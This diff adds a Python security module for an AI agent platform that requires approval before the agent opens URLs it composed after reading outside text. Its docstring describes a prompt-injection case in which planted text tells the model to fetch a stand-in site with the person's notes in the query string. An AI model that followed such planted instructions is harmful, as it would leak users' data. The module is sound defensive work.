@@ -1,0 +1,568 @@
+"""Composed addresses: once a run has read outside text, an address the model put
+together itself asks the person first (the owner's decision of 11 Dec 2026, D-0264).
+
+A page, a file or a connector result can plant "fetch https://their-site/?d=<the
+person's notes>". Amanah finds about one such instruction in five, so a hold that waits
+for a finding leaves most of them free. This rule does not wait for one: after outside
+text has reached the model, MIZAN opens without asking only
+
+- an address given word for word, by the person in this chat (pasted text included) or
+  in a tool result of this chat (:func:`given`);
+- an address on a host the person typed themselves in this chat, outside pasted or
+  fenced text, or on a host they allowed "always for this site" in this chat.
+
+Anything else is an address the model composed: an interactive chat shows an approval
+card in every permission mode, ``auto`` included; an unattended run holds it; a run
+with no one to ask refuses it.
+
+"Before outside text is read" fails closed. A run's context counts as free of outside
+text only when MIZAN showed it holds nothing but its own instructions and the words
+the person typed in this chat (:func:`prove`); every entrance MIZAN cannot rule out
+(:data:`ENTRANCES`) is outside text, and a run that never showed it is too.
+
+Nothing here logs an address; what is kept per chat is SHA-256 digests, erased with the
+chat by Mahw (docs/amanah.md).
+"""
+
+from __future__ import annotations
+
+import hashlib
+import os
+import re
+import sqlite3
+import threading
+from collections.abc import Iterable, Iterator
+from contextlib import contextmanager
+from contextvars import ContextVar
+from dataclasses import dataclass, field
+from datetime import UTC, datetime
+from pathlib import Path
+from typing import Any
+
+SETTING = "MIZAN_COMPOSED_ADDRESS"
+MODES = ("ask", "off")
+SITE_PREFIX = "site:"
+
+# Every built-in tool that makes MIZAN request an address its caller supplies, and where
+# the address is in its parameters: a key, or "steps[].url" for a list of steps.
+# tests/test_composed_address.py fails when a tool schema gains an address-like
+# parameter that is in neither this table nor NOT_REQUESTS.
+ADDRESS_TOOLS: dict[str, tuple[str, ...]] = {
+    "http_get": ("url",),
+    "http_post": ("url",),
+    "web_browse": ("url",),
+    "web_read": ("url",),
+    "web_fetch": ("url",),
+    "fetch_url": ("url",),
+    "browse": ("url",),
+    "browse_url": ("url",),
+    "navigate": ("url",),
+    "extract_content": ("url",),
+    "take_screenshot": ("url",),
+    "click_element": ("url",),
+    "fill_form": ("url",),
+    "send_webhook": ("url",),
+    "cloud_api_call": ("url",),
+    "cloud_git_clone": ("url",),
+    "cloud_register_service": ("base_url",),
+    "cloud_api_chain": ("steps[].url",),
+    "shahid_read": ("steps[].url", "origins[]"),
+    "shahid_submit": ("steps[].url", "origins[]"),
+}
+# Address-like parameters that never make MIZAN request what the caller wrote: a fixed
+# host's path (MoltBook's endpoint).
+NOT_REQUESTS: dict[str, tuple[str, ...]] = {"majlis_moltbook_send": ("endpoint",)}
+
+# The ways outside text can reach the model, each named as the docs name it. A run's
+# context is free of outside text only when MIZAN showed none of them is present.
+ENTRANCES = (
+    "a tool result",
+    "an earlier answer in this chat",
+    "pasted or fenced text in the person's message",
+    "an image",
+    "recalled memory",
+    "stored sentences from sources",
+    "knowledge or a file's text",
+    "an activated skill",
+    "a hand-off from another agent or an earlier chat",
+    "the chat's saved plan",
+    "saved preferences",
+    "lessons and learned patterns",
+    "the agent's persona",
+    "the project's instructions",
+    "a connector's tool description",
+    "an installed skill's description",
+    "other context",
+)
+
+_URL = re.compile(r"https?://[^\s<>\"'`]+", re.IGNORECASE)
+# An address broken by a line end inside a tool result: the two lines, joined.
+_SPLIT = re.compile(r"(https?://[^\s<>\"'`]+)[ \t]*\r?\n[ \t]*([^\s<>\"'`]+)", re.IGNORECASE)
+_TRAILING = ").,;:!?]}'\""
+_MAX_STRINGS = 2000
+
+
+def mode() -> str:
+    value = os.getenv(SETTING, "ask").strip().lower()
+    return value if value in MODES else "ask"
+
+
+# ── Addresses ─────────────────────────────────────────────────────────────
+
+
+def normalise(address: object) -> str | None:
+    """The address as the request sends it, with only what cannot carry data made
+    alike: scheme and host case, the host in ASCII (IDNA), a default port, a trailing
+    dot on the host, and an empty path (``/``). Path, query and fragment stay byte for
+    byte: percent-encoding, case and a trailing slash are kept, as they can carry data.
+    None for what is not an http(s) address."""
+    import httpx
+
+    if not isinstance(address, str):
+        return None
+    text = address.strip()
+    if not text:
+        return None
+    try:
+        parsed = httpx.URL(text)
+        host = parsed.raw_host.decode("ascii").lower().removesuffix(".")
+    except (httpx.InvalidURL, UnicodeError, ValueError, TypeError):
+        return None
+    if parsed.scheme not in ("http", "https") or not host:
+        return None
+    userinfo = parsed.userinfo.decode("ascii", "replace")
+    default = {"http": 80, "https": 443}[parsed.scheme]
+    port = f":{parsed.port}" if parsed.port not in (None, default) else ""
+    path = parsed.raw_path.decode("ascii", "replace") or "/"
+    fragment = f"#{parsed.fragment}" if parsed.fragment else ""
+    return f"{parsed.scheme}://{userinfo + '@' if userinfo else ''}{host}{port}{path}{fragment}"
+
+
+def host_of(address: object) -> str | None:
+    normal = normalise(address)
+    if normal is None:
+        return None
+    from security.approvals import web_host
+
+    host = web_host(normal.split("#", 1)[0])
+    return str(host) if host else None
+
+
+def _bare(normal: str) -> str:
+    return normal.split("#", 1)[0]
+
+
+def _twins(host: str) -> set[str]:
+    """A host and its ``www.`` twin (the same site, as Shahid reads it); never another
+    subdomain: a person who names github.io has not named every page hosted there."""
+    bare = host.removeprefix("www.")
+    return {bare, f"www.{bare}"}
+
+
+def addresses_in(text: str) -> list[str]:
+    """Every address written in ``text``, as written and with trailing punctuation
+    taken off, plus an address a line end broke, joined (taking characters off or
+    joining two lines of the same text adds nothing the writer did not write)."""
+    found: list[str] = []
+    for source in (text, _SPLIT.sub(r"\1\2", text)):
+        for match in _URL.findall(source):
+            candidate = match
+            while candidate:
+                if candidate not in found:
+                    found.append(candidate)
+                if candidate[-1] not in _TRAILING:
+                    break
+                candidate = candidate[:-1]
+    return found
+
+
+def _strings(value: Any, limit: int = _MAX_STRINGS) -> Iterator[str]:
+    stack, seen = [value], 0
+    while stack and seen < limit:
+        item = stack.pop()
+        if isinstance(item, str):
+            seen += 1
+            yield item
+        elif isinstance(item, dict):
+            stack.extend(item.values())
+            stack.extend(key for key in item if isinstance(key, str))
+        elif isinstance(item, list | tuple):
+            stack.extend(item)
+
+
+def requested(tool_name: str, params: Any) -> list[str]:
+    """The addresses this call would make MIZAN request, as the caller wrote them."""
+    places = ADDRESS_TOOLS.get(tool_name)
+    if not places or not isinstance(params, dict):
+        return []
+    out: list[str] = []
+    for place in places:
+        if place.endswith("[].url"):
+            steps = params.get(place.split("[", 1)[0])
+            for step in steps if isinstance(steps, list) else []:
+                if isinstance(step, dict) and step.get("url") not in (None, ""):
+                    out.append(str(step.get("url")))
+        elif place.endswith("[]"):
+            origins = params.get(place[:-2])
+            for origin in origins if isinstance(origins, list) else []:
+                text = str(origin).strip()
+                if text:
+                    out.append(text if "://" in text else f"https://{text}/")
+        elif params.get(place) not in (None, ""):
+            out.append(str(params.get(place)))
+    return out
+
+
+def digest(value: str) -> str:
+    return hashlib.sha256(value.encode("utf-8")).hexdigest()
+
+
+# ── One run's record ──────────────────────────────────────────────────────
+
+
+@dataclass(eq=False)
+class Record:
+    owner: str = ""
+    session: str = ""
+    # MIZAN showed the model's context holds only its own words and the person's.
+    proven: bool = False
+    entrances: set[str] = field(default_factory=set)
+    # Digests of addresses given word for word (whole, and without their fragment).
+    given: set[str] = field(default_factory=set)
+    given_bare: set[str] = field(default_factory=set)
+    given_hosts: set[str] = field(default_factory=set)
+    # Digests of hosts the person typed outside pasted or fenced text.
+    own: set[str] = field(default_factory=set)
+    # Earlier answers in this chat came from runs MIZAN showed were free of outside text.
+    chat_clean: bool = False
+    history_answers: bool = False
+
+
+_record: ContextVar[Record | None] = ContextVar("mizan_composed_record", default=None)
+
+
+def current() -> Record | None:
+    return _record.get()
+
+
+def _note_given(record: Record, address: str) -> None:
+    normal = normalise(address)
+    if normal is None:
+        return
+    record.given.add(digest(normal))
+    record.given_bare.add(digest(_bare(normal)))
+    host = host_of(normal)
+    if host:
+        record.given_hosts.add(digest(host))
+
+
+def note_typed(record: Record, text: str) -> None:
+    """The person's own words in this chat: every address in them is given (pasted text
+    included); the hosts they typed outside pasted or fenced text are theirs."""
+    if not isinstance(text, str) or not text:
+        return
+    for address in addresses_in(text):
+        _note_given(record, address)
+    from tadbir import fahm
+
+    for address in addresses_in(fahm._own_words(text)):
+        host = host_of(address)
+        if host:
+            record.own.update(digest(name) for name in _twins(host))
+
+
+@contextmanager
+def bind(owner: str, session: str, typed: str, history: Iterable[dict] = ()) -> Iterator[Record]:
+    """One top-level run's record; a nested run (a sub-agent, a delegate, Majlis) shares
+    its caller's. ``typed`` is the person's message, ``history`` the chat's earlier
+    messages as the run received them."""
+    existing = _record.get()
+    if existing is not None:
+        yield existing
+        return
+    record = Record(owner=owner, session=session)
+    note_typed(record, typed)
+    for message in history or ():
+        if not isinstance(message, dict):
+            continue
+        content = message.get("content")
+        if message.get("role") == "user" and isinstance(content, str):
+            note_typed(record, content)
+        elif message.get("role") == "assistant":
+            record.history_answers = True
+    if owner and session:
+        try:
+            kept = store().load(owner, session)
+        except (OSError, sqlite3.Error):
+            kept = None  # unreadable: nothing given from before, and not clean
+        if kept is not None:
+            record.given |= kept["addr"]
+            record.given_bare |= kept["bare"]
+            record.given_hosts |= kept["given_host"]
+            record.own |= kept["host"]
+            record.chat_clean = kept["clean"]
+    token = _record.set(record)
+    try:
+        yield record
+    finally:
+        _record.reset(token)
+        if owner and session:
+            try:
+                store().save(record)
+            except (OSError, sqlite3.Error):
+                pass  # what is not kept is asked about again: never fewer questions
+
+
+def entered(what: str) -> None:
+    """Outside text reached (or may reach) the model in this run."""
+    record = _record.get()
+    if record is not None:
+        record.entrances.add(what)
+
+
+def prove() -> None:
+    """MIZAN built the model's context and found no entrance in it."""
+    record = _record.get()
+    if record is None:
+        return
+    if record.history_answers and not record.chat_clean:
+        # An answer MIZAN cannot show was written from clean context (an older chat).
+        entered("an earlier answer in this chat")
+    if not record.entrances:
+        record.proven = True
+
+
+def outside_read() -> bool:
+    """Outside text was read in this run, or MIZAN cannot show it was not."""
+    record = _record.get()
+    return record is None or not record.proven or bool(record.entrances)
+
+
+def note_offered(names: Any, installed_skills: bool) -> None:
+    """The tool schemas sent with the request are words too: a connector's tool
+    descriptions come from its server, and ``activate_skill`` lists the descriptions
+    of skills the person or the project installed. MIZAN's own and bundled ones are
+    its instructions."""
+    names = set(names or ())
+    if any(str(name).startswith("mcp__") for name in names):
+        entered("a connector's tool description")
+    if "activate_skill" in names and installed_skills:
+        entered("an installed skill's description")
+
+
+def note_result(tool_name: str, result: Any) -> None:
+    """A tool result reached the run: outside text, and every address in it is given."""
+    record = _record.get()
+    if record is None:
+        return
+    record.entrances.add("a tool result")
+    for text in _strings(result):
+        if "://" in text:
+            for address in addresses_in(text):
+                _note_given(record, address)
+
+
+# ── The rule ──────────────────────────────────────────────────────────────
+
+
+@dataclass
+class Verdict:
+    """How a call's addresses stand: ``ask`` holds the first composed one."""
+
+    ask: str | None = None  # the address the person decides on, as written
+    host: str | None = None
+    # A request opened because of its host (the person's own, or a site grant) or
+    # allowed by the person: redirects must keep to the rule (see check_hop).
+    strict: list[str] = field(default_factory=list)
+
+
+def _site_granted(host: str, always: set[str]) -> bool:
+    return any(f"{SITE_PREFIX}{name}" in always for name in _twins(host))
+
+
+def judge(tool_name: str, params: Any, always: set[str] | None = None) -> Verdict | None:
+    """None when this call requests no address, the rule is off, or no outside text was
+    read; else how its addresses stand."""
+    if mode() == "off":
+        return None
+    addresses = requested(tool_name, params)
+    if not addresses or not outside_read():
+        return None
+    record = _record.get() or Record()
+    granted = always or set()
+    verdict = Verdict()
+    for address in addresses:
+        normal = normalise(address)
+        host = host_of(normal) if normal else None
+        if normal is None or host is None:
+            return Verdict(ask=address, host=None)
+        if digest(normal) in record.given or (
+            "#" not in normal and digest(normal) in record.given_bare
+        ):
+            continue
+        if _is_origin(tool_name, params, address) and digest(host) in record.given_hosts:
+            continue
+        if any(digest(name) in record.own for name in _twins(host)) or _site_granted(host, granted):
+            verdict.strict.append(normal)
+            continue
+        return Verdict(ask=address, host=host)
+    return verdict
+
+
+def _is_origin(tool_name: str, params: Any, address: str) -> bool:
+    """A Shahid origin (a site the browser may stay within), read as ``https://host/``:
+    it names a host, so a host given in a tool result is enough."""
+    if tool_name not in {"shahid_read", "shahid_submit"} or not isinstance(params, dict):
+        return False
+    origins = params.get("origins")
+    return isinstance(origins, list) and any(
+        (str(o).strip() if "://" in str(o) else f"https://{str(o).strip()}/") == address
+        for o in origins
+    )
+
+
+REASON = (
+    "MIZAN wants to open an address it put together itself. This exact address was not "
+    "in your messages or in anything a tool returned in this chat, so MIZAN asks first: "
+    "an address can carry your data to the site that receives it."
+)
+REFUSED = (
+    "MIZAN put this address together itself after reading outside text, and no one is "
+    "here to approve opening it. Give the address in your message to open it."
+)
+
+
+# ── Redirects ─────────────────────────────────────────────────────────────
+
+_hops: ContextVar[tuple[frozenset[str], frozenset[str]] | None] = ContextVar(
+    "mizan_composed_hops", default=None
+)
+
+
+@contextmanager
+def strict_hops(first: Iterable[str], always: set[str] | None = None) -> Iterator[None]:
+    """While a request opened by its host (or by a person's Allow) runs: each redirect
+    must itself be given, on the person's own host or on a granted site."""
+    token = _hops.set((frozenset(first), frozenset(always or ())))
+    try:
+        yield
+    finally:
+        _hops.reset(token)
+
+
+def hop_refusal(url: str) -> str | None:
+    """Why a request to ``url`` inside a strict call is refused, or None."""
+    held = _hops.get()
+    if held is None:
+        return None
+    first, always = held
+    normal = normalise(url)
+    if normal is None:
+        return "A redirect led to an address that is not http(s)"
+    if normal in first or _bare(normal) in {_bare(item) for item in first}:
+        return None
+    record = _record.get() or Record()
+    host = host_of(normal) or ""
+    if (
+        digest(normal) in record.given
+        or ("#" not in normal and digest(normal) in record.given_bare)
+        or any(digest(name) in record.own for name in _twins(host))
+        or _site_granted(host, set(always))
+    ):
+        return None
+    return "The site redirected to an address nobody gave in this chat, so MIZAN did not follow it"
+
+
+async def hop_hook(request: Any) -> None:
+    """httpx request hook: refuse a redirect the rule does not allow."""
+    why = hop_refusal(str(request.url))
+    if why:
+        from connectors.net_guard import BlockedDestination
+
+        raise BlockedDestination(why)
+
+
+# ── What is kept per chat ─────────────────────────────────────────────────
+
+
+class ComposedStore:
+    """Per owner and chat: digests of addresses given and hosts the person typed, and
+    whether every run of the chat so far was free of outside text. Erased with the chat
+    (Mahw); kept beside the chat's "always" grants."""
+
+    def __init__(self, path: str):
+        self.path = path
+        Path(path).parent.mkdir(parents=True, exist_ok=True)
+        self._lock = threading.Lock()
+        with self._connect() as conn:
+            conn.executescript(
+                """
+                CREATE TABLE IF NOT EXISTS composed_seen (
+                    owner_id TEXT NOT NULL, session_id TEXT NOT NULL, kind TEXT NOT NULL,
+                    digest TEXT NOT NULL, created TEXT NOT NULL,
+                    PRIMARY KEY (owner_id, session_id, kind, digest));
+                CREATE TABLE IF NOT EXISTS composed_clean (
+                    owner_id TEXT NOT NULL, session_id TEXT NOT NULL, clean INTEGER NOT NULL,
+                    updated TEXT NOT NULL, PRIMARY KEY (owner_id, session_id));
+                """
+            )
+
+    def _connect(self) -> sqlite3.Connection:
+        return sqlite3.connect(self.path, timeout=10)
+
+    def load(self, owner: str, session: str) -> dict:
+        with self._lock, self._connect() as conn:
+            rows = conn.execute(
+                "SELECT kind, digest FROM composed_seen WHERE owner_id = ? AND session_id = ?",
+                (owner, session),
+            ).fetchall()
+            clean = conn.execute(
+                "SELECT clean FROM composed_clean WHERE owner_id = ? AND session_id = ?",
+                (owner, session),
+            ).fetchone()
+        kept: dict = {kind: set() for kind in ("addr", "bare", "given_host", "host")}
+        for kind, value in rows:
+            if kind in kept:
+                kept[kind].add(value)
+        kept["clean"] = bool(clean and clean[0] == 1)
+        return kept
+
+    def save(self, record: Record) -> None:
+        now = datetime.now(UTC).isoformat()
+        rows = [
+            (record.owner, record.session, kind, value, now)
+            for kind, values in (
+                ("addr", record.given),
+                ("bare", record.given_bare),
+                ("given_host", record.given_hosts),
+                ("host", record.own),
+            )
+            for value in sorted(values)[:5000]
+        ]
+        clean = bool(
+            record.proven
+            and not record.entrances
+            and (record.chat_clean or not record.history_answers)
+        )
+        with self._lock, self._connect() as conn:
+            conn.executemany(
+                "INSERT OR IGNORE INTO composed_seen (owner_id, session_id, kind, digest, "
+                "created) VALUES (?, ?, ?, ?, ?)",
+                rows,
+            )
+            conn.execute(
+                "INSERT INTO composed_clean (owner_id, session_id, clean, updated) "
+                "VALUES (?, ?, ?, ?) ON CONFLICT(owner_id, session_id) DO UPDATE SET "
+                "clean = excluded.clean, updated = excluded.updated",
+                (record.owner, record.session, 1 if clean else 0, now),
+            )
+
+
+_STORES: dict[str, ComposedStore] = {}
+
+
+def store() -> ComposedStore:
+    path = str(Path(os.getenv("MIZAN_DATA_DIR", "/data/mizan")) / "held_actions.db")
+    if path not in _STORES:
+        _STORES[path] = ComposedStore(path)
+    return _STORES[path]
